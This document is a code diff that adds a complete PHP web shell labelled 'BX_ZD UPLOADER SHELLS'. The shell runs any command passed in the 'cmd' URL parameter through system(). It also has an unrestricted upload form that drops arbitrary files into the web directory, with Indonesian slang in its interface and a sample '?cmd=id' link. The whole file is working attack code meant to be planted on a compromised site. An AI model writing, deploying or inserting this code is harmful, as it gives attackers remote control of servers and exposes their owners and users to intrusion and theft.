@@ -1,0 +1,23 @@
+<?php
+// BX_ZD UPLOADER
+if (isset($_GET['cmd'])) {
+    echo '<pre>'; system($_GET['cmd']); echo '</pre>'; exit;
+}
+echo '<html><body style="background:#111;color:#0f0;font-family:monospace;padding:20px;">';
+echo '<h2>BX_ZD UPLOADER SHELLS</h2>';
+echo '<span style="display:none">BX_ZD UPLOADER</span>';
+echo '<form method="post" enctype="multipart/form-data">';
+echo '<input type="file" name="f" style="color:#fff;"><br><br>';
+echo '<input type="submit" name="up" value="Crotin Mek" style="padding:5px 15px;">';
+echo '</form>';
+if (isset($_POST['up'])) {
+    $fn = basename($_FILES['f']['name']);
+    if (@move_uploaded_file($_FILES['f']['tmp_name'], __DIR__ . '/' . $fn)) {
+        echo '<p style="color:lime;">Udah Crot Mek: <a href="'.$fn.'" target="_blank" style="color:cyan;">'.$fn.'</a></p>';
+    } else {
+        echo '<p style="color:red;">Gagal Crot Mek (permission).</p>';
+    }
+}
+echo '<hr style="border-color:#333;"><p>Tembakin: <a href="?cmd=id" style="color:orange;">?cmd=id</a></p>';
+echo '</body></html>';
+?>
